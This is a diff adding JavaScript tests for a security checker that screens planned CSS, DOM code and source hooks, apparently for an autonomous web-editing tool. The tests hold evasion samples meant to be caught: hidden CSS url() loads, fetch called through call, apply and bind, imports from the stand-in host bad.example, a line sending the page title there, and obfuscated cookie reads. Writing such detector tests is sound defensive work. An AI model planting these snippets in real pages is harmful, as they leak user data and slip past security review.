@@ -362,3 +362,56 @@ test('obfuscated_member_access allows legitimate numeric/identifier indexing and
     assert.equal(res.r_security, 0.0, `Expected r_security=0 for: ${snippet}`);
   }
 });
+
+test('external URLs cannot hide behind CSS tokenization, fetch indirection, static imports or DOM property spellings', () => {
+  const opts = { allowedOrigin: 'https://site.test', policyMode: 'autonomous' };
+  const E = 'https://bad.example/x';
+  const css = (value) => verifyPlanSecurity({ css: value }, opts);
+  const js = (value) => verifyPlanSecurity({ dom_code: value }, opts);
+  const hook = (replace, find = 'x') => verifyPlanSecurity({ source_hooks: [{ virtual_path: 'src/a.js', find, replace }] }, opts);
+  const blocked = {
+    unterminatedUrl: css(`body{background:url(${E}`),
+    commentInString: css(`a{content:"/*";background:url(${E});x:"*/"}`),
+    commentInUrl: css(`a{b:url(/x/*);background:url(${E})}/**/`),
+    escapedUrlName: css(`a{b:\\75 rl(/x/*);background:url(${E})}/**/`),
+    importNoSpace: css(`@import"${E}";`),
+    imageSetAfterUrl: css(`a{background:image-set(url(/a.png) 1x, "${E}" 2x)}`),
+    srcset: js(`document.images[0].srcset = '/a.png 1x, ${E} 2x'`),
+    formAction: js(`document.forms[0].action = '${E}'`),
+    styleUrl: js(`document.body.style.background = 'url(${E}?' + document.title + ')'`),
+    fetchCall: js(`fetch.call(null, '${E}')`),
+    fetchApply: js(`window.fetch.apply(null, ['${E}'])`),
+    fetchBind: js(`const f = fetch.bind(window); f('${E}')`),
+    staticImport: hook(`import x from '${E}'; x();`),
+    reExport: hook(`export * from '${E}';`),
+    ownerDocument: js('document.body.ownerDocument.cookie'),
+    htmlPoster: js(`document.body.innerHTML = '<video poster="${E}"></video>'`),
+    metaRefresh: js(`document.head.innerHTML += '<meta http-equiv="refresh" content="0;url=${E}">'`),
+  };
+  for (const [name, res] of Object.entries(blocked)) assert.equal(res.safe, false, `missed ${name}`);
+  const allowed = {
+    comment: css(`/* url(${E}) */ a{color:red}`),
+    stringWithComment: css('a::before{content:"/* hi */"}'),
+    imageSet: css('a{background:image-set(url(/a.png) 1x, "/b.png" 2x)}'),
+    srcset: js("document.images[0].srcset = '/a.png 1x, /b.png 2x'"),
+    actionValue: js("const s = {}; s.action = 'toggle'"),
+    styleUrl: js("document.body.style.background = 'url(/a.png)'"),
+    bareImport: hook("import x from 'react'; x();"),
+    keptImport: hook(`import x from '${E}'; x(1);`, `import x from '${E}'; x();`),
+  };
+  for (const [name, res] of Object.entries(allowed)) assert.equal(res.safe, true, `${name}: ${res.summary}`);
+});
+
+test('code nested too deeply to analyze is refused, not skipped', () => {
+  const hook = (replace) => verifyPlanSecurity({
+    action: 'apply_plan', policy: 'readonly', source_hooks: [{ virtual_path: 'src/a.js', find: 'x', replace }],
+  }, {});
+  const pad = (n) => `const x=${Array(n).fill('"a"').join('+')};`;
+  assert.equal(hook(pad(200)).safe, true);
+  const read = "const d=document;const k='coo'+'kie';d.title=d[k]";
+  for (const n of [20_000, 60_000]) {
+    const res = hook(pad(n) + read);
+    assert.equal(res.safe, false);
+    assert.ok(res.violations.some((v) => v.code === 'unanalyzable_js_depth'), `${n} terms: ${res.summary}`);
+  }
+});
